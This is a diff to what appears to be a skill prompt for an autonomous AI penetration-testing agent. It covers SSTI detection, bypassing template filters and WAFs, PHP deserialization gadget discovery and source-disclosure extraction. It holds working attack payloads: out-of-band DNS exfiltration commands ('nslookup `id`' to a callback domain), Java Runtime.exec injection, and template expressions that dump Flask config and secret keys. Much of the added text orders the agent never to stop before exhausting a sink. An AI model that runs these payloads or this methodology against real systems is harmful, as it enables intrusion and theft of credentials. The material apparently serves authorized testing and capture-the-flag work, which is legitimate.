@@ -32,6 +32,14 @@ This skill covers the SIX classic RCE primitives:
 5. Media + document pipelines -- ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
 6. SSRF-to-RCE chains -- gopher://, FastCGI, Redis, internal admin UIs
 
+**TOOLING (avoids self-inflicted failures):** SSTI / eval / injection payloads are
+full of shell- and URL-hostile characters (`{{ }} $ ' " ; | ( ) < >` and template
+braces). Send them with `execute_code` (Python `requests`, exact string) rather
+than raw `execute_curl`, so the payload reaches the app INTACT instead of being
+mangled by shell quoting or URL parsing. If you do use curl, single-quote the URL
+and rely on the wrapper's globbing-off; but `execute_code` is the reliable path
+for brace/quote-heavy payloads.
+
 ---
 
 ## PRE-CONFIGURED SETTINGS (from project settings)
@@ -52,6 +60,37 @@ Aggressive payloads (file write / shell):{rce_aggressive_payloads}
 - Default to OOB DNS oracle when available -- it has the lowest target footprint.
 - Treat WAF-encoded errors and 500s as data points, NOT proof. Proof requires a
   controlled output you can correlate to your input.
+- A framework DEBUG CONSOLE reached from an error/traceback page (a Werkzeug/Flask
+  debugger with EVALEX, a Rails web-console, a Symfony profiler, a Django debug
+  page, a Spring Boot actuator) is a POSSIBLE RCE avenue but is very often an
+  UNINTENDED deployment artifact rather than the planted vulnerability -- and it is
+  usually gated by a numeric PIN, a signed token, or a secret. Give such a console
+  ONE bounded, evidence-driven unlock attempt, then GATE it: if it stays locked, if
+  its auth/unlock endpoint reports `exhausted` / `locked` / rate-limited, or if the
+  gating secret cannot be derived from what the target actually leaks, DECLARE IT A
+  DEAD END and pivot back to the application's OWN request-handling surface -- the
+  parameters, headers, cookies, request bodies, and uploads it processes, and whatever
+  it parses or evaluates. Do NOT burn
+  the engagement grinding PIN candidates, brute-forcing a signing secret, or forging
+  sessions for a console you cannot unlock -- that is a classic way a solvable target
+  runs out the clock. The intended sink almost always lives in the app's own logic,
+  not in a debug wrapper; an unreachable console is one dead avenue, never the reason
+  to stop testing the rest of the surface.
+- BEFORE YOU GIVE UP, WRITE A "FINAL SUMMARY", OR CALL `complete` ON AN UNSOLVED TARGET -- run
+  this blocking self-check; skipping it is the single most common way a SOLVABLE eval/template
+  target is thrown away. (a) If you EVER saw your input evaluated or rendered server-side even
+  once -- a math result, an object repr, ANY reflected value that changed when your payload
+  changed -- then you HAVE a confirmed sink, and you may NOT stop, summarize, or declare defeat
+  until the SCRIPTED object-graph BFS has run to exhaustion from that sink (every root object,
+  PUBLIC attributes AND integer indices, depth at least 5, every leaf grepped for the objective).
+  A give-up written while that traversal queue is unfinished is FORBIDDEN -- go run the sweep
+  instead. (b) If you never confirmed a sink, you have not proven absence, you have merely not
+  finished DISCOVERY: you MUST first run the full engine-identification matrix (a non-49 `7*7` is
+  Jinja-only and rules out NOTHING -- confirm with an object/variable-reflection probe) and
+  mechanically drive any multi-step / stateful flow all the way to its rendered artifact before
+  concluding "not reflected". Only once BOTH branches are genuinely on record in your transcript
+  may you report a target as unsolved. Running low on iterations is a reason to SCRIPT the
+  remaining sweep in one harness, never a reason to stop early with the queue unfinished.
 
 ---
 
@@ -198,9 +237,164 @@ If sstimap reports an engine + injection point, take the suggested PoC and re-ru
 manually via execute_curl to capture the exact payload form.
 
 If sstimap fails but you suspect SSTI (param reflected in HTML, framework hints
-present), drop to manual probes. See `RCE Payload Reference` -> SSTI section
-for engine-specific math probes (Jinja2 `{{{{7*7}}}}`, Freemarker `${{7*7}}`,
-ERB `<%= 7*7 %>`, etc.). If math evaluates -> SSTI confirmed.
+present), drop to manual probes. Fingerprint the ENGINE first -- there is NO
+universal SSTI oracle:
+
+- **Arithmetic-evaluating engines** (Jinja2, Twig, Freemarker, Velocity, ERB,
+  Smarty, Mako) evaluate a math probe to `49` (Jinja2 `{{{{7*7}}}}`, Freemarker
+  `${{7*7}}`, ERB `<%= 7*7 %>`). Math evaluating -> SSTI confirmed.
+- **When template DELIMITER characters are FILTERED (`{{` `}}` `%` `$` `<` `>` rejected --
+  e.g. a `400`/"forbidden characters" the instant you send one):** a blocked delimiter is
+  NOT evidence of "no SSTI," and it is NOT a reason to abandon the parameter or fall back
+  to SQLi/other classes. Consider that your input may land INSIDE a template construct the
+  application ALREADY wrote, where the engine's delimiters already surround the injection
+  point -- in which case you must NOT add your own delimiters at all. Test that hypothesis
+  DELIMITER-FREE: send a bare, neutral expression -- a simple arithmetic or boolean
+  placeholder such as `A op B` -- that contains NONE of the filtered characters, alongside
+  a plain-literal control, and DIFF THE WHOLE RESPONSE between them: body content,
+  structure, length, status code, error text, and timing. ANY difference that tracks the
+  COMPUTED value rather than the characters you typed is evidence the input was evaluated;
+  do not assume the effect surfaces in any one place -- inspect the entire response and its
+  shape, not a single field. Confirm on the exact sink/URL/method you will exploit. Only
+  after a delimiter-free bare probe is ALSO inert there may you write the endpoint off.
+  Filtered delimiters mean "try delimiter-free," never "give up on the vector."
+- **Logic-less / sandboxed engines** (Django templates, Handlebars, Mustache,
+  Liquid, Go text/template) do NOT compute `7*7`; they render empty, echo it, or
+  raise a template error the app may swallow into a blank page/redirect. A probe
+  that does NOT return `49` is therefore NOT evidence of "not SSTI" -- it may be
+  the WRONG probe for THIS engine. Confirm these by the engine's own variable/tag
+  facility: render something the engine exposes and diff against a control (e.g.
+  Django `{{% debug %}}`, but ONLY when `DEBUG=True` and the debug context processor
+  is on -- on a production app it renders nothing). What a confirmed injection yields
+  is engine- and target-dependent -- sometimes code execution, sometimes only data
+  already in scope. Both are valid outcomes; pursue whichever the engine and objective
+  actually allow. Do not assume a readable secret is present, and do not assume RCE is
+  reachable.
+  **MANDATORY positive canary before you ever write off a sandboxed sink.** An inert
+  arithmetic probe (the 7*7 probe not returning 49) proves NOTHING on these engines, so do NOT
+  stop there and do NOT default to it. To decide eval-vs-no-eval you MUST render something
+  GUARANTEED to be in scope and inspect HOW it comes back: pick a root object your recon shows
+  the context exposes (in most web frameworks the request object is always present), render it
+  BARE, and read the output. If it returns as an OBJECT / structure repr (a type name, an
+  address, a container's contents) the expression WAS evaluated -> sink CONFIRMED; if your exact
+  source text returns verbatim (your delimiters echoed unchanged) it was not. Run this positive
+  object-render canary on the SAME sink/URL/method you will exploit, and run it BEFORE ever
+  concluding "renders literally / not a sink." Never let an arithmetic-only probe -- or a value
+  echoed on some OTHER page -- stand in for this check. Only after this positive canary is inert
+  on the exact sink may you move on from it.
+  See "Logic-less / sandboxed engines" in `RCE Payload Reference`.
+- **Oracle discipline -- SSTI confirmation is MONOTONIC.** The MOMENT any probe returns a
+  positive evaluation signal on a sink -- an engine object rendered as its repr (a framework
+  request/response/session/config object printing as its `<... object ...>` form), a computed
+  arithmetic result, or a context variable resolving to its value -- that sink is CONFIRMED
+  injectable: record it and move to extraction on THAT sink. A LATER probe that renders empty
+  or inert (an engine comment that strips to nothing, a tag/char the filter removed, a payload
+  the sandbox silently ignores) is AMBIGUOUS: empty output is NOT proof of "no evaluation," and
+  it MUST NOT retract, downgrade, or "rule out" a sink that already produced a positive. Do not
+  let an inert probe talk you out of a sink that has evaluated. And ALWAYS run the oracle on the
+  EXACT sink/URL/method you will exploit -- a literal render on one page (e.g. a value echoed
+  verbatim elsewhere) says nothing about a different endpoint that compiles the value as a
+  template; never generalize a "no eval" verdict across sinks.
+- **Sink commitment -- do NOT diffuse across sinks.** Once ONE sink is CONFIRMED (per the
+  oracle above), STOP hunting for other injection points and EXTRACT from that sink to
+  exhaustion first -- only one working sink is ever needed, and finding "no eval" on other
+  parameters/pages/endpoints is NOT progress. From the confirmed sink, run the object-graph
+  walk as a SYSTEMATIC breadth-first sweep, not scattered one-off guesses:
+    1. list every ROOT object the render exposes by printing each one;
+    2. for each, print its PUBLIC attribute / index names (dump the object, read what it shows);
+    3. breadth-first, descend ONE public hop and print the result, diffing each;
+    4. QUEUE any child that looks like configuration, secret, cryptographic, serializer, or
+       storage/connection state for a deeper hop;
+    5. keep a written list of which object.path you have already expanded, so you never re-walk
+       one and never quit while the queue is non-empty;
+    6. continue until the target datum (a signing key, a config value, a credential, the flag)
+       surfaces. You have NOT exhausted a confirmed sink until every reachable public path is
+       printed -- do not abandon it to go re-hunt sinks.
+- **Deferred / stateful sinks:** the render may happen on a LATER request than
+  the one you inject on (welcome/confirmation pages, generated emails/PDFs,
+  dynamically-built JS/CSS, multi-step wizards). Carry the session forward and
+  drive the ENTIRE flow to its rendered artifact before concluding "not
+  reflected." For a directly-reflected sink you can conclude from the injection
+  response itself; but where the sink COULD be stateful/deferred, absence of
+  reflection on the injection request alone does not rule SSTI out.
+  - **Drive stateful/multi-step flows mechanically:** use a SESSION-PERSISTING client
+    (`execute_code` with a python requests.Session / cookie jar), NOT independent one-off
+    `execute_curl` calls -- every step depends on the cookies and CSRF/anti-forgery token
+    the previous step set. Before each step's POST, re-fetch that step's page and re-extract
+    the FRESH token plus any hidden/state-carrying fields from its HTML, then submit. A step
+    that keeps "redirecting back to the start" means server-side state was lost: fix the
+    session/cookie/token handling -- do NOT conclude the flow is unreachable and abandon the
+    vector. This tooling failure is the single most common reason a real stateful SSTI is
+    wrongly written off.
+  - **Seed-then-render:** when the value you control is STORED at one step and re-rendered at
+    another, place the payload in the EARLIEST field that gets stored (expect input filters
+    THERE), then request the LATER view that re-renders it -- the injection fires, and your
+    proof appears, on the RE-RENDER request (often a GET), not on the step you submitted to.
+    Enumerate every view/method that could re-render a stored value.
+- **GATE -- a confirmed sink of ONE class does NOT close the other classes on the SAME
+  input; finish the stored-render matrix before you downgrade.** One input can be several
+  sinks at once. Observing that a value is reflected in a browser-executable context (an
+  HTML/JS reflection -- an XSS sink) does NOT establish that it is "only" XSS: the identical
+  stored value can ALSO be compiled by a server-side template engine, deserialized, or
+  concatenated into a query. It is a recurring, run-losing mistake to let a client-side (or
+  any other) positive TALK YOU OUT OF a server-side-injection hypothesis on the same value --
+  they are not mutually exclusive, and confirming one is not evidence against another. You may
+  NOT reclassify a value as "just XSS / not a template sink" or move off it until the
+  STORED-RENDER MATRIX below has come back inert on EVERY downstream view:
+    1. Seed a positive object-render canary (render a root object the context exposes and read
+       its repr -- NOT an arithmetic-only probe, which proves nothing on sandboxed engines) in
+       the EARLIEST field where the value is stored.
+    2. Then request EVERY downstream view that could re-render that stored value -- the
+       follow-up/confirmation view, any profile/summary/detail page, generated artifacts
+       (emails/PDFs/exports), and a fresh re-GET of the same step -- NOT only the immediate
+       response to the request you submitted on.
+    3. Diff EACH rendered view against a control seed for an evaluation signal.
+  Absence of evaluation on the submission response alone is NOT a negative; on stateful/
+  deferred sinks the render is routinely deferred to a later view. Only after the FULL matrix
+  is inert on every downstream view may you drop the template-injection hypothesis for that
+  input. Record which views you fetched; "it looked like XSS" is not grounds to skip the matrix.
+
+#### 4B-bis. Filter / WAF bypass for character-restricted template sinks
+
+A confirmed template sink often sits behind an INPUT blacklist and/or an OUTPUT check.
+Do NOT conclude "SSTI is dead" because your first canonical payload is rejected -- the
+engine is still compiling your input; you only need syntax that AVOIDS the blocked
+tokens. Work it as a constraint-satisfaction problem, not a fixed recipe:
+
+1. **Map the constraint first (measure, never guess).** Probe each structural
+   metacharacter in isolation (`{{{{`, `}}}}`, `{{%`, `%}}`, `_`, `.`, `[`, `]`, `|`, `(`,
+   `'`, `"`, `~`) and record which ones the app rejects and with what message. Note any
+   OUTPUT validation too (e.g. the reflected field must stay numeric or match a regex).
+   You now know EXACTLY which syntax you must route around -- discovered from the target,
+   never assumed.
+2. **Output braces (`{{{{ }}}}`) blocked -> emit another way.** Expression braces are only
+   ONE way an engine produces output. If they are filtered, obtain output via:
+   - a statement/tag construct the engine still renders (Jinja/Twig `{{% ... %}}`,
+     ERB `<% ... %>`), combined with SHADOWING a variable the template already emits on
+     its own -- reassign that in-scope name so the template's OWN output expression
+     carries your value out;
+   - an engine debug/dump tag, or an error-based leak (force your value into an exception
+     message the app echoes back);
+   - a stored-then-rendered field (see 4B "seed-then-render") whose LATER view emits it.
+3. **Dot (`.`) blocked -> attribute access without dots.** Use the engine's attribute
+   filter (`|attr('NAME')`) or its map/lookup helpers instead of dotted access.
+4. **Subscript (`[` `]`) blocked -> index without brackets.** Reach items via
+   `|attr('...')(k)` forms, `|first`/`|last`/`|map`/`|list` filters, slicing helpers, or
+   methods reached through the attribute filter.
+5. **Underscore (`_`) blocked -> build reserved names without a literal `_`.** Compose the
+   character from a string escape or concatenation the engine evaluates (hex/unicode
+   escapes inside a string literal, `~`-concatenation, `chr()`-style helpers) so the
+   blocked byte never appears in your INPUT while the engine still resolves the name.
+6. **Satisfy the OUTPUT check.** If the reflected field is validated, keep THAT field
+   compliant (e.g. leave it numeric) and route your real output to a DIFFERENT part of
+   the response -- a shadowed variable, a second injected field, or an error string --
+   so the check passes while your data still lands in the body.
+
+Every concrete gadget above is a PLACEHOLDER: the exact global/object, the exact escape,
+and the exact emit path are target-specific -- derive them from step 1's constraint map
+and the engine's own object graph (the 4B breadth-first extraction walk), never from a
+memorised payload. A blacklist that blocks the "textbook" chain is a signal to enumerate
+the SURVIVING syntax, not to abandon the class.
 
 #### 4C. Insecure deserialization (CONDITIONAL on `RCE_DESERIALIZATION_ENABLED`)
 
@@ -352,10 +546,19 @@ Before classifying a finding, verify:
   be load spikes, not your payload.)
 - Is the response derived from the executed command (output, timing) or could it
   be a static error / WAF block message?
-- For timing oracles: is the delta >= 800ms vs baseline AND reproducible? Below
-  that threshold = noise, not RCE.
-- For SSTI: did `7*7` produce 49 (or `7*'7'` produce string repetition)? Just
-  reflecting the literal probe text is NOT SSTI -- the engine must evaluate it.
+- For timing oracles: is the delta both REPRODUCIBLE and clearly above the target's
+  OWN measured jitter? Measure baseline variance first -- a few hundred ms can be pure
+  noise on a slow/proxied target, while a `sleep 5` should stand out far beyond it.
+  Judge against the observed noise floor, not a fixed cutoff, and prefer a longer sleep
+  to separate signal from jitter when the margin is tight.
+- For SSTI on an arithmetic-evaluating engine: did `7*7` produce 49 (or `7*'7'`
+  produce string repetition)? Just reflecting the literal probe text is NOT SSTI
+  -- the engine must evaluate it. But do NOT invert this into "no 49 means no
+  SSTI": on a logic-less/sandboxed engine (Django templates, Handlebars,
+  Mustache, Liquid, Go) `7*7` never computes, yet a rendered context variable or
+  a `{{% debug %}}`-style context dump straight from the engine IS confirmed SSTI
+  (data disclosure). Confirm by the engine's own facility, and drive stateful
+  sinks to their deferred render before declaring the class dead.
 """
 
 
@@ -458,9 +661,14 @@ Look for the `.oast.fun` domain (e.g. `abc123xyz.oast.fun`). This is your
 **REGISTERED_DOMAIN**. It is cryptographically tied to the running client --
 random subdomains will NOT route back.
 
+> `oast.fun` is the DEFAULT public interactsh server. If the project configured a
+> different OOB provider or a self-hosted interactsh, pass that host to `-server`
+> instead. Against an egress-restricted target no callback arrives -- treat that as
+> INCONCLUSIVE, not proof the vector is dead.
+
 ### Step 3: Inject OOB payloads pointing at REGISTERED_DOMAIN
 
-**Universal Unix DNS (works in 95% of environments):**
+**Unix DNS exfil (works ONLY where the target can make outbound DNS queries -- egress-filtered / air-gapped / no-resolver targets never call back, so silence here is INCONCLUSIVE, not proof of no RCE):**
 ```
 ;nslookup `id`.REGISTERED_DOMAIN
 ;dig +short `whoami`.REGISTERED_DOMAIN
@@ -604,6 +812,51 @@ print(base64.b64encode(payload.encode()).decode())
 ```
 
 Inject as cookie or POST body. Confirm via OOB.
+
+**When no framework gadget fits -- look for the app's OWN gadget class.** If the
+target does not autoload a known framework's vulnerable classes, a `phpggc` /
+framework chain will never fit -- but that does NOT mean the sink is unexploitable,
+and it is NOT evidence that "only built-in objects are reachable". Applications very
+commonly define their own class with a dangerous magic method, and an unserialize
+sink very often type-checks its result: an `instanceof SomeClass` gate, or an error
+like "invalid object type", NAMES the exact class the sink expects -- and any class
+the sink checks for is loaded server-side and IS your gadget target. Do not conclude
+"no usable gadget" until you have recovered the application's own source.
+- **Recover the app's classes + magic methods.** Hunt for source-code or backup-artifact disclosure to
+  learn the app's class names and their magic methods (`__wakeup` / `__destruct` /
+  `__toString` / `__call`, or any method the sink itself then invokes on the object):
+  exposed backup or editor artifacts (`.bak` / `~` / `.old` / `.orig` / `.swp` files,
+  backup directories), an exposed `.git`, config/include leaks, and verbose errors or
+  stack traces that name files or classes. This is the step most often missed when a
+  deserialization sink is CONFIRMED yet "no gadget" seems to apply.
+- **When you FIND a disclosure surface, EXTRACT the raw source -- do not blind-guess
+  class names.** A source-, backup-, or config-disclosure endpoint that returns rendered HTML, a wrapper
+  page, a redirect, or a `404` for your first guess is NOT exhausted. Pull the RAW file:
+  append the script names you already know exist to the disclosure path, request a
+  directory index, and above all read the source of the VERY sink/script you are already
+  attacking plus whatever it `include`s / `require`s -- try each with and without common
+  backup suffixes. The sink's own source is the jackpot: it literally spells out the class
+  the object-type check expects, that class's properties, and the exact method that fires
+  the payload -- everything the gadget needs. Reading one retrievable source file beats any
+  amount of class-name guessing; treat blind/combinatorial class-name brute-forcing as a
+  LAST resort only after raw-source retrieval has genuinely failed, never as a substitute
+  for reading a disclosure surface you have already located.
+  When you fetch through a disclosure surface, read the RAW BYTES, not a rendered view: a
+  `200` that shows only a page shell, a formatted/highlighted listing, or no code at all
+  means you got the RENDERED output, not the source. Re-request it as raw -- a `.bak` /
+  `.txt` / `~` suffix, a `?raw` / view-source-style parameter the endpoint accepts, a
+  `phar://` / `file://` / `php://filter` wrapper, or the file one directory level up -- and
+  judge success ONLY by grepping the bytes you received for structural tokens (`<?php`,
+  `class `, `function `, `instanceof`, `require` / `include`), never by whether the browser
+  view superficially looks like source. A disclosure attempt that returned none of those
+  tokens has NOT been tried properly and must not be marked exhausted.
+- **Confirm a class is loaded with the deserialize oracle.** Unserializing a class name
+  the server knows yields a full object; an unknown name yields `__PHP_Incomplete_Class`.
+  Use that differential to verify a candidate class is actually loaded before investing
+  in the full payload.
+- **Then build it:** serialize an instance of THAT class with attacker-controlled
+  properties that reach its dangerous method, deliver it through the same sink (for a
+  `phar://` sink, as the archive's serialized metadata/manifest), and trigger it.
 
 ### Python pickle
 
@@ -801,6 +1054,86 @@ $ex.waitFor()
 ```
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 *{T(java.lang.Runtime).getRuntime().exec('id')}
+```
+
+**Logic-less / sandboxed engines (arithmetic does NOT evaluate -- this is expected, NOT "no SSTI")**
+
+These engines do not compute `7*7`; a non-`49` result is NOT proof the sink is inert.
+Confirm them by their own variable/tag facility. What is reachable depends on the engine:
+pure logic-less engines (Mustache) expose only data already in scope, while others
+(Handlebars via prototype gadgets, Go) can escalate. Treat data disclosure and code
+execution as co-equal outcomes and pursue whichever the engine allows.
+```
+Django templates (Python/Django) -- SANDBOXED
+{% debug %}                          -> dumps the ENTIRE render context (read it for secrets)
+{{ known_context_var }}              -> renders any variable the view passed to the template
+{% for k, v in some_dict.items %}{{ k }}={{ v }}{% endfor %}
+  Do NOT expect {{7*7}} to work here; Django templates raise TemplateSyntaxError on it (often
+  swallowed by an app catch-all -> blank page or redirect). __class__ object traversal is
+  not available on Django templates; assess impact from what the engine actually exposes
+  rather than assuming either outcome.
+
+  PUBLIC-ATTRIBUTE GADGET WALK (when tag/statement syntax AND dunder are BOTH filtered):
+  a sandboxed engine whose {% %}-style tags (and {% debug %}) are unavailable, and whose _-prefixed
+  attributes are blocked, has NOT closed the variable-expression graph. You can still descend the
+  PUBLIC (non-underscore) attribute/index chain of EVERY object the context exposes -- dump EACH
+  root object to see what it is (the framework's own request/response/session/user objects and
+  whatever else is in scope), not only the app's own variables. Framework internals reached this
+  way often hold a secret the app never passed into the template -- application configuration,
+  cryptographic or session material, serializers, and cache/storage/connection state are the usual
+  homes. Method (enumerate, do not guess):
+  dump each root object -> read the public attribute/index names it prints -> descend ONE public
+  hop at a time ( {{ ROOT.pubA.INDEX.pubB }} ... ) -> diff what each hop returns -> continue
+  until a config- or secret-bearing internal surfaces. Map the chain from what actually prints;
+  there is no single canonical path -- it depends on which objects THIS context exposes.
+  CRITICAL -- an OPAQUE object repr is an EXPAND node, NOT a dead end. Most framework objects print
+  as `<SomeClassName ...>` and do NOT list their own attributes, and a sandboxed template gives you
+  no dir()/vars() to enumerate them. So a `<X object>` repr (or an empty render) at a hop is NOT
+  evidence of "nothing here" -- the useful children are simply hidden behind the repr. Expand such
+  a node WITHOUT introspection by: (a) INDEXING it as a sequence -- try `.0`, `.1`, `.2` -- in case
+  it is a list / tuple / collection of children; (b) using the CLASS NAME shown in its repr as the
+  lead (you read that name from the LIVE output, so it needs no prior app knowledge): look up or
+  infer that class's documented PUBLIC attributes and try each as the next hop; (c) descending
+  through EVERY wrapper child even when the child's own repr is ALSO opaque. The secret usually sits
+  2-5 PUBLIC hops deep behind one or more opaque wrapper objects, so a depth-1 dump of a root object
+  is NEVER sufficient -- you may not declare a root object exhausted (or say "no secret reachable
+  here") until every opaque child it exposes has itself been expanded by (a)+(b)+(c).
+
+  AUTOMATE THIS WALK AS ONE SCRIPT -- do NOT do it hop-by-hop across separate tool calls. The walk
+  is a breadth-first search over potentially hundreds of expressions, each one needing the full
+  request sequence to your reflected sink; done by hand you lose the queue, repeat yourself, and
+  stall out before the deep hop. Instead write a SINGLE `execute_code` harness that owns the entire
+  traversal: (1) a `render(expr)` helper that drives the exact request flow to your confirmed sink
+  -- reusing the session/auth and any multi-step sequence you already proved -- and returns the
+  reflected output for one expression; (2) a work queue seeded with the in-scope root variables (the
+  framework's default context / context-processor names, plus any roots you observed rendering);
+  (3) a loop that pops a node, builds its child expressions -- integer indices .0 .. .N AND a list
+  of candidate PUBLIC attribute names you assemble (generic framework-internal names, plus the class
+  names you read out of the live opaque reprs) -- and calls `render()` on each; (4) classify each
+  result: parse-error or empty -> prune; a NEW opaque object repr -> push that child (bound depth to
+  ~5, keep a visited set to avoid cycles); a scalar/string -> record it as a leaf; (5) match every
+  leaf against your objective pattern and print the winning expression path and its value.
+  Constrain every generated expression to the EXACT syntax the target proved it accepts (only the
+  characters and forms that survived your filter probes). The script's mechanical discipline --
+  never skipping a child, never losing the queue -- is what reaches a secret buried several hops
+  deep; let the script DISCOVER the path, never hard-code one.
+
+Handlebars (Node)   {{this}} / {{#each this}}{{@key}}={{this}}{{/each}}   (data; escalate via prototype gadget)
+Mustache (many)     {{.}} / {{#section}}...{{/section}}                    (pure logic-less -> data disclosure only)
+Liquid (Ruby)       {{ page }} / {{ site }} / {{ settings }} / {% assign %}
+Go text/template    {{ . }} prints the whole data object; {{ printf "%d" 49 }}
+```
+
+**Data-disclosure primitives**
+
+Many engines expose data already in the render context; enumerate it as one avenue
+alongside any code-execution path:
+```
+Jinja2 / Flask : {{ config }}   (Flask config, often SECRET_KEY)    {{ self.__dict__ }}
+Twig           : {{ _context }} (all template vars)                 {{ dump() }} (Debug extension)
+Django         : {% debug %}    {{ context_var }}
+Any engine     : a secret/credential surfaced from the render context is a complete,
+                 reportable win -- no code execution needed.
 ```
 
 **Pug (Node.js)**
